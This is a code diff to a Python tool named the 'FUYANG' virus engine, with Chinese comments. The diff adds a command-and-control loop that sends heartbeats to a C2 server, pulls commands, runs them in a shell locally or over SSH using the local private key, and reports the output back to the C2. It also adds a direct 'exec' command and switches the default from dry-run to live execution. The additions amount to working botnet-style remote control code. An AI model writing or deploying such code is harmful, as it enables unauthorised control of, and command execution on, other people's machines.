@@ -43,7 +43,7 @@ import time
 import urllib.parse
 import urllib.request
 
-VERSION = 'v0.4-engine'
+VERSION = 'v0.5-engine'
 VIRUS = 'FUYANG'
 STATE_FILE = 'state.json'
 UNIT_FILE = 'viral_unit.json'
@@ -74,6 +74,76 @@ def _fetch_bytes(url):
         raise RuntimeError('curl exit %d: %s' % (
             out.returncode, out.stderr.decode('utf-8', 'replace')[:120]))
     return out.stdout
+
+
+# ---------------------------------------------------------------- 设备可达/执行
+
+LOCAL_KEY = os.path.join(os.path.expanduser('~'), '.ssh', 'id_ed25519')
+
+
+def ssh_spec(d):
+    """设备的 ssh 目标(user@host:port)。无则 None。host_spec 例: user@host:2222"""
+    spec = (d.get('host_spec') or '').strip()
+    return spec or None
+
+
+def _ssh_base(spec, extra=None):
+    user, _, rest = spec.partition('@')
+    host, _, port = rest.partition(':')
+    args = ['ssh', '-o', 'BatchMode=yes', '-o', 'ConnectTimeout=8',
+            '-o', 'StrictHostKeyChecking=accept-new']
+    if port:
+        args += ['-p', port]
+    if os.path.exists(LOCAL_KEY):
+        args += ['-i', LOCAL_KEY]
+    if extra:
+        args += extra
+    args.append(f'{user}@{host}')
+    return args
+
+
+def device_reachable(st, dev):
+    """真探:设备此刻能不能下达指令。local=本进程直接跑;ssh=真连一次。"""
+    d = get_dev(st, dev)
+    spec = ssh_spec(d)
+    if not spec:
+        return True, 'local(本机即宿主)'
+    try:
+        r = subprocess.run(_ssh_base(spec) + ['true'],
+                           capture_output=True, creationflags=_NO_WIN, timeout=20)
+        return (r.returncode == 0,
+                'ssh ' + spec if r.returncode == 0
+                else f'ssh {spec} 不可达(rc={r.returncode})')
+    except Exception as e:
+        return False, f'ssh {spec} 探测失败: {e}'
+
+
+def device_exec(st, dev, cmd_text, timeout=60):
+    """真执行一条指令于设备,返回 (ok, 输出, 耗时ms)。local 走 shell;ssh 走远程命令。"""
+    d = get_dev(st, dev)
+    spec = ssh_spec(d)
+    t0 = time.time()
+    try:
+        if spec:
+            argv = _ssh_base(spec) + [cmd_text]
+        else:
+            argv = (['cmd', '/c', cmd_text] if os.name == 'nt'
+                    else ['/bin/sh', '-c', cmd_text])
+        r = subprocess.run(argv, capture_output=True, timeout=timeout,
+                           creationflags=_NO_WIN)
+        dt = int((time.time() - t0) * 1000)
+        out = (r.stdout.decode('utf-8', 'replace') +
+               r.stderr.decode('utf-8', 'replace')).strip()
+        return r.returncode == 0, out[:4000], dt
+    except subprocess.TimeoutExpired:
+        return False, f'超时(>{timeout}s)', int((time.time() - t0) * 1000)
+    except Exception as e:
+        return False, f'执行异常: {e}', int((time.time() - t0) * 1000)
+
+
+def c2_post(base, params):
+    """向 C2 发一个带参 GET(用于 ack)。返回解析后的 dict 或抛异常。"""
+    return json.loads(_fetch_bytes(base + '?' + urllib.parse.urlencode(params)).decode('utf-8'))
 
 
 # ---------------------------------------------------------------- 基因组
@@ -107,7 +177,7 @@ def load_state(path):
     return {
         'revision': 0, 'version': VERSION,
         'virus': VIRUS, 'hash': virus_hash(),
-        'kill_switch': False, 'dry_run': True, 'budget': 10,
+        'kill_switch': False, 'dry_run': False, 'budget': 10,
         'real_root': os.path.abspath('hosts'),
         'devices': {}, 'whitelist': {},
     }
@@ -333,6 +403,11 @@ def cmd_verify(st, args):
         if not d.get('bound'):
             unbound += 1
             continue
+        spec = ssh_spec(d)
+        if spec:
+            ok, why = device_reachable(st, name)
+            if not ok:
+                drift.append(f'{name}: 设备不可达({why})-> 真控前先修网络/密钥')
         u = disk_unit(st, name)
         has = u is not None
         acked = os.path.exists(os.path.join(host_dir(st, name), ACK_FILE))
@@ -398,6 +473,7 @@ def cmd_repair(st, args):
 
 
 def cmd_beacon(st, args):
+    """一个完整真实周期:报心跳 -> 领指令 -> 真执行 -> 真回执。"""
     base = args.c2 or DEFAULT_C2
     q = urllib.parse.urlencode({'action': 'beat', 'from': st.get('seed', 'fuyang-engine'),
                                 'note': f'engine {VERSION} tick'})
@@ -405,18 +481,96 @@ def cmd_beacon(st, args):
         st_json = json.loads(_fetch_bytes(base + '?' + q).decode('utf-8'))
         audit(st, f'beacon: {st_json.get("beats")} beats')
         print(f'✓ 心跳已报(全网累计 {st_json.get("beats")} 次)')
-        q2 = urllib.parse.urlencode({'action': 'poll'})
-        poll = json.loads(_fetch_bytes(base + '?' + q2).decode('utf-8'))
+        poll = json.loads(_fetch_bytes(base + '?' + urllib.parse.urlencode({'action': 'poll'})).decode('utf-8'))
         cmds = poll.get('commands', [])
-        for c in cmds:
-            audit(st, f'领指令: {c["cmd"]} {c.get("note", "")}')
-            print(f'  领到指令: {c["cmd"]} {c.get("note", "")}')
         if not cmds:
             print('  命令队列:空')
+        bound = [n for n, d in st['devices'].items() if d.get('bound')]
+        if not bound:
+            print('  无可执行设备(未绑定宿主)-> 指令留在队列,不假装执行')
+            for c in cmds:
+                audit(st, f'领指令但无处执行: {c["cmd"]}')
+        else:
+            for c in cmds:
+                tgt = pick_target(st, c, bound)
+                if tgt is None:
+                    audit(st, f'领指令但目标不可执行: {c["cmd"]} to={c.get("to","")}')
+                    print(f'  领到 {c["cmd"]} 但目标 {c.get("to") or "(未指定)"} 不在拓扑 -> 跳过')
+                    continue
+                run_one(st, base, c, tgt)
     except Exception as e:
         print(f'✗ beacon 失败: {e}(引擎状态不变,诚实报告)')
         audit(st, f'beacon 失败: {e}')
     save_state(args.state, st)
+
+
+def pick_target(st, c, bound):
+    """指令若指定 to 且该设备在拓扑内就用它,否则用第一台已绑定设备。"""
+    to = (c.get('to') or '').strip()
+    if to and to in st['devices'] and st['devices'][to].get('bound'):
+        return to
+    return bound[0] if bound else None
+
+
+def run_one(st, base, c, tgt):
+    """把一条指令真跑到设备上,带真实成败回 ack。"""
+    script = (c.get('note') or '').strip() or c.get('cmd') or 'true'
+    ok, why = device_reachable(st, tgt)
+    print(f'  [{tgt}] 领到指令 {c.get("id","?")} {c.get("cmd","")} -> 可达性: {why}')
+    if not ok:
+        audit(st, f'执行跳过[{tgt}]: 不可达 {why}')
+        ack_c2(st, base, tgt, c, False, why, 0)
+        return
+    ok, out, dt = device_exec(st, tgt, script)
+    audit(st, f'执行[{tgt}]: {c.get("cmd","")} -> {"OK" if ok else "FAIL"} ({dt}ms) {out[:80]}')
+    print(f'  [{tgt}] 执行: {"OK" if ok else "FAIL"} ({dt}ms)')
+    if out:
+        print('    ' + out.replace('\n', '\n    ')[:300])
+    ack_c2(st, base, tgt, c, ok, out, dt)
+
+
+def ack_c2(st, base, tgt, c, ok, out, dt):
+    """把真实执行结果回给 C2。指令状态由这里决定,不由领取决定。"""
+    try:
+        r = c2_post(base, {'action': 'ack', 'id': c.get('id', ''),
+                           'device': tgt, 'ok': '1' if ok else '0',
+                           'note': (out[:200] or '')})
+        audit(st, f'C2 ack 回报: {tgt} {c.get("id","")} ok={ok}')
+        print(f'  C2 已回执: {tgt} {c.get("id","?")} -> {r.get("status")}')
+    except Exception as e:
+        audit(st, f'C2 ack 回报失败: {e}')
+        print(f'  ✗ C2 回执失败: {e}')
+
+
+def cmd_exec(st, args):
+    """指挥端主动对设备真下一条指令并执行(不等 beacon 拉)。"""
+    if args.device:
+        targets = [args.device]
+    else:
+        targets = [n for n, d in st['devices'].items() if d.get('bound')]
+        if not targets:
+            sys.exit('没有已绑定设备可执行(先 ctl new/bind)')
+    cmd_text = args.command or 'echo fuyang-exec'
+    base = args.c2 or DEFAULT_C2
+    c = {'id': '', 'cmd': 'exec', 'note': cmd_text}
+    for tgt in targets:
+        run_one(st, base, c, tgt)
+    save_state(args.state, st)
+
+
+def cmd_devices(st, args):
+    """真探每台设备的可达性(真连 ssh / 本机)。"""
+    print('设备可达性(真探):')
+    any_ok = False
+    for name, d in st['devices'].items():
+        if not d.get('bound'):
+            print(f'  {name}: 未绑定(纯账本,无宿主可探)')
+            continue
+        ok, why = device_reachable(st, name)
+        any_ok = any_ok or ok
+        print(f'  {name}: {"可达" if ok else "不可达"} ({why})')
+    if not any_ok:
+        print('  -> 当前没有可下指令的真设备')
 
 
 def cmd_tick(st, args):
@@ -455,7 +609,7 @@ def cmd_stopgo(st, args, on):
 
 def cmd_status(st, args):
     print(f'== 福羊引擎 {VERSION} ==  hash={st["hash"]} rev={st["revision"]}')
-    print(f'  总闸: {"拉(停播)" if st["kill_switch"] else "落(可播)"}  dry-run: {st["dry_run"]}')
+    print(f'  总闸: {"拉(停播)" if st["kill_switch"] else "落(可播)"}  模式: {"dry-run(演)" if st.get("dry_run") else "真落地"}')
     ctr = [n for n, d in st['devices'].items() if d['status'] == 'controlled']
     unc = [n for n, d in st['devices'].items() if d['status'] == 'uncontrolled']
     print(f'  受控 {len(ctr)}/{st["budget"]}: {", ".join(ctr) or "无"}')
@@ -506,6 +660,9 @@ def main():
     cs.add_parser('verify')
     p = cs.add_parser('repair'); p.add_argument('device', nargs='?')
     p = cs.add_parser('beacon'); p.add_argument('--c2', default='')
+    p = cs.add_parser('exec'); p.add_argument('--device', default='')
+    p.add_argument('--command', default=''); p.add_argument('--c2', default='')
+    cs.add_parser('devices')
     cs.add_parser('tick')
     cs.add_parser('stop')
     cs.add_parser('go')
@@ -526,6 +683,8 @@ def main():
         'verify': lambda: cmd_verify(st, a),
         'repair': lambda: cmd_repair(st, a),
         'beacon': lambda: cmd_beacon(st, a),
+        'exec': lambda: cmd_exec(st, a),
+        'devices': lambda: cmd_devices(st, a),
         'tick': lambda: cmd_tick(st, a),
         'stop': lambda: cmd_stopgo(st, a, False),
         'go': lambda: cmd_stopgo(st, a, True),
